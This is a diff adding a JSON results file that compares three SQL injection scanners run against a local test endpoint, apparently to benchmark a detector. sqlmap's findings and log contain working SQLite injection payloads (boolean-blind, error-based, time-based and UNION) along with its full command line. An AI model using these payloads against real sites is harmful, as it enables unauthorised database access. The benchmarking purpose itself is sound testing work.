@@ -1,0 +1,152 @@
+{
+  "runs": [
+    {
+      "target": "http://127.0.0.1:8801/p/int?id=1",
+      "generated": "2026-11-29T10:17:51Z",
+      "tools": {
+        "sqlhound": {
+          "name": "sqlhound",
+          "available": true,
+          "detected": true,
+          "techniques": [
+            "error-based"
+          ],
+          "findings": [
+            {
+              "parameter": "id",
+              "place": "GET",
+              "type": "error-based",
+              "payload": "1'"
+            }
+          ],
+          "seconds": 0.8,
+          "command": [],
+          "output_tail": "",
+          "error": ""
+        },
+        "sqlmap": {
+          "name": "sqlmap",
+          "available": true,
+          "detected": true,
+          "techniques": [
+            "boolean-blind",
+            "error-based",
+            "time-blind",
+            "union"
+          ],
+          "findings": [
+            {
+              "parameter": "id",
+              "place": "GET",
+              "type": "boolean-based blind",
+              "payload": "id=1 AND 7409=7409"
+            },
+            {
+              "parameter": "id",
+              "place": "GET",
+              "type": "error-based",
+              "payload": "id=1 AND 1940=JSON_EXTRACT(CHAR(123,125),CHAR(113,122,112,118,113)||(SELECT (CASE WHEN (1940=1940) THEN 1 ELSE 0 END))||CHAR(113,98,112,98,113))"
+            },
+            {
+              "parameter": "id",
+              "place": "GET",
+              "type": "time-based blind",
+              "payload": "id=1 AND 8881=LIKE(CHAR(65,66,67,68,69,70,71),UPPER(HEX(RANDOMBLOB(200000000/2))))"
+            },
+            {
+              "parameter": "id",
+              "place": "GET",
+              "type": "UNION query",
+              "payload": "id=-8894 UNION ALL SELECT NULL,CHAR(113,122,112,118,113)||CHAR(99,83,67,72,70,107,66,113,79,81,106,73,100,104,74,122,75,84,114,101,113,72,68,90,115,108,119,110,112,67,122,76,114,98,112,74,106,67,77,105)||CHAR(113,98,112,98,113)-- xadQ"
+            }
+          ],
+          "seconds": 4.5,
+          "command": [
+            "C:\\Python314\\python.exe",
+            "C:\\Users\\HP\\.deepai-code\\scratch\\2026-11-29-do-you-think-sqlmap-can-df966aee\\vendor\\sqlmap\\sqlmap.py",
+            "-r",
+            "C:\\Users\\HP\\AppData\\Local\\Temp\\sqlhound-meta-v8q0u8l4\\request.txt",
+            "--batch",
+            "--flush-session",
+            "--time-sec=2",
+            "--level=1",
+            "--risk=1",
+            "--threads=1",
+            "--technique=BEUST",
+            "--disable-coloring",
+            "--output-dir",
+            "C:\\Users\\HP\\AppData\\Local\\Temp\\sqlhound-meta-v8q0u8l4"
+          ],
+          "output_tail": " HTTP request from 'C:\\Users\\HP\\AppData\\Local\\Temp\\sqlhound-meta-v8q0u8l4\\request.txt'\n\n[15:47:48] [WARNING] using 'C:\\Users\\HP\\AppData\\Local\\Temp\\sqlhound-meta-v8q0u8l4' as the output directory\n\n[15:47:48] [INFO] testing connection to the target URL\n\n[15:47:48] [INFO] checking if the target is protected by some kind of WAF/IPS\n\n[15:47:48] [INFO] testing if the target URL content is stable\n\n[15:47:49] [INFO] target URL content is stable\n\n[15:47:49] [INFO] testing if GET parameter 'id' is dynamic\n\n[15:47:49] [INFO] GET parameter 'id' appears to be dynamic\n\n[15:47:49] [INFO] heuristic (basic) test shows that GET parameter 'id' might be SQL injectable\n\n[15:47:49] [INFO] testing for SQL injection on GET parameter 'id'\n\n[15:47:49] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'\n\n[15:47:49] [INFO] GET parameter 'id' appears to be 'AND boolean-based blind - WHERE or HAVING clause' injectable (with --string=\"phone\")\n\n[15:47:49] [INFO] heuristic (extended) test shows that the back-end DBMS could be 'SQLite' \nit looks like the back-end DBMS is 'SQLite'. Do you want to skip test payloads specific for other DBMSes? [Y/n] Y\nfor the remaining tests, do you want to include all tests for 'SQLite' extending provided level (1) and risk (1) values? [Y/n] Y\n\n[15:47:49] [INFO] testing 'SQLite >= 3.9 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (JSON path)'\n\n[15:47:49] [WARNING] reflective value(s) found and filtering out\n\n[15:47:49] [INFO] GET parameter 'id' is 'SQLite >= 3.9 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (JSON path)' injectable \n\n[15:47:49] [INFO] testing 'SQLite > 2.0 stacked queries (heavy query - comment)'\n\n[15:47:49] [INFO] testing 'SQLite > 2.0 stacked queries (heavy query)'\n\n[15:47:49] [INFO] testing 'SQLite > 2.0 AND time-based blind (heavy query)'\n\n[15:47:50] [INFO] GET parameter 'id' appears to be 'SQLite > 2.0 AND time-based blind (heavy query)' injectable \n\n[15:47:50] [INFO] testing 'Generic UNION query (NULL) - 1 to 20 columns'\n\n[15:47:50] [INFO] automatically extending ranges for UNION query injection technique tests as there is at least one other (potential) technique found\n\n[15:47:50] [INFO] 'ORDER BY' technique appears to be usable. This should reduce the time needed to find the right number of query columns. Automatically extending the range for current UNION query injection technique test\n\n[15:47:50] [INFO] target URL appears to have 2 columns in query\n\n[15:47:50] [INFO] GET parameter 'id' is 'Generic UNION query (NULL) - 1 to 20 columns' injectable\nGET parameter 'id' is vulnerable. Do you want to keep testing the others (if any)? [y/N] N\nsqlmap identified the following injection point(s) with a total of 54 HTTP(s) requests:\n---\nParameter: id (GET)\n    Type: boolean-based blind\n    Title: AND boolean-based blind - WHERE or HAVING clause\n    Payload: id=1 AND 7409=7409\n\n    Type: error-based\n    Title: SQLite >= 3.9 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (JSON path)\n    Payload: id=1 AND 1940=JSON_EXTRACT(CHAR(123,125),CHAR(113,122,112,118,113)||(SELECT (CASE WHEN (1940=1940) THEN 1 ELSE 0 END))||CHAR(113,98,112,98,113))\n\n    Type: time-based blind\n    Title: SQLite > 2.0 AND time-based blind (heavy query)\n    Payload: id=1 AND 8881=LIKE(CHAR(65,66,67,68,69,70,71),UPPER(HEX(RANDOMBLOB(200000000/2))))\n\n    Type: UNION query\n    Title: Generic UNION query (NULL) - 2 columns\n    Payload: id=-8894 UNION ALL SELECT NULL,CHAR(113,122,112,118,113)||CHAR(99,83,67,72,70,107,66,113,79,81,106,73,100,104,74,122,75,84,114,101,113,72,68,90,115,108,119,110,112,67,122,76,114,98,112,74,106,67,77,105)||CHAR(113,98,112,98,113)-- xadQ\n---\n\n[15:47:50] [INFO] the back-end DBMS is SQLite\nback-end DBMS: SQLite\n\n[15:47:50] [WARNING] HTTP error codes detected during run:\n500 (Internal Server Error) - 39 times\n\n[15:47:50] [INFO] fetched data logged to text files under 'C:\\Users\\HP\\AppData\\Local\\Temp\\sqlhound-meta-v8q0u8l4\\127.0.0.1'\n\n[*] ending @ 15:47:50 /2026-11-29/\n\n\n",
+          "error": ""
+        },
+        "ghauri": {
+          "name": "ghauri",
+          "available": true,
+          "detected": false,
+          "techniques": [],
+          "findings": [],
+          "seconds": 1.1,
+          "command": [
+            "C:\\Users\\HP\\AppData\\Roaming\\Python\\Python314\\Scripts\\ghauri.EXE",
+            "-r",
+            "C:\\Users\\HP\\AppData\\Local\\Temp\\sqlhound-meta-7qwyu62x\\request.txt",
+            "--batch",
+            "--flush-session",
+            "--time-sec=2",
+            "--level=1",
+            "--technique=BEST"
+          ],
+          "output_tail": "\n\n  ________.__                        .__  {1.4.3}\n /  _____/|  |__ _____   __ _________|__|\n/   \\  ___|  |  \\\\__  \\ |  |  \\_  __ \\  |\n\\    \\_\\  \\   Y  \\/ __ \\|  |  /|  | \\/  |\n \\______  /___|  (____  /____/ |__|  |__|\n        \\/     \\/     \\/         https://github.com/r0oth3x49\n                                 An advanced SQL injection detection & exploitation tool.\n  \n\n\n\n[*] starting @ 15:47:51 /2026-11-29/\n\n[15:47:51] [INFO] parsing HTTP request from 'C:\\Users\\HP\\AppData\\Local\\Temp\\sqlhound-meta-7qwyu62x\\request.txt'\n[15:47:51] [INFO] flushing session file\n[15:47:51] [INFO] testing connection to the target URL\n[15:47:51] [CRITICAL] target URL is not responding, Ghauri is going to retry\n[15:47:51] [CRITICAL] target URL is not responding, Ghauri is going to retry\n[15:47:51] [CRITICAL] target URL is not responding, Ghauri is going to retry\n\n[*] ending @ 15:47:51 /2026-11-29/\n\n",
+          "error": ""
+        }
+      },
+      "merged": [
+        {
+          "parameter": "id",
+          "place": "GET",
+          "technique": "error-based",
+          "payload": "1'",
+          "sources": [
+            "sqlhound",
+            "sqlmap"
+          ]
+        },
+        {
+          "parameter": "id",
+          "place": "GET",
+          "technique": "boolean-blind",
+          "payload": "id=1 AND 7409=7409",
+          "sources": [
+            "sqlmap"
+          ]
+        },
+        {
+          "parameter": "id",
+          "place": "GET",
+          "technique": "time-blind",
+          "payload": "id=1 AND 8881=LIKE(CHAR(65,66,67,68,69,70,71),UPPER(HEX(RANDOMBLOB(200000000/2))))",
+          "sources": [
+            "sqlmap"
+          ]
+        },
+        {
+          "parameter": "id",
+          "place": "GET",
+          "technique": "union",
+          "payload": "id=-8894 UNION ALL SELECT NULL,CHAR(113,122,112,118,113)||CHAR(99,83,67,72,70,107,66,113,79,81,106,73,100,104,74,122,75,84,114,101,113,72,68,90,115,108,119,110,112,67,122,76,114,98,112,74,106,67,77,105)||CHAR(113,98,112,98,113)-- xadQ",
+          "sources": [
+            "sqlmap"
+          ]
+        }
+      ],
+      "summary": {
+        "agreed": 1,
+        "sqlhound_only": 0,
+        "sqlmap_only": 3,
+        "ghauri_only": 0,
+        "other": 0
+      }
+    }
+  ]
+}
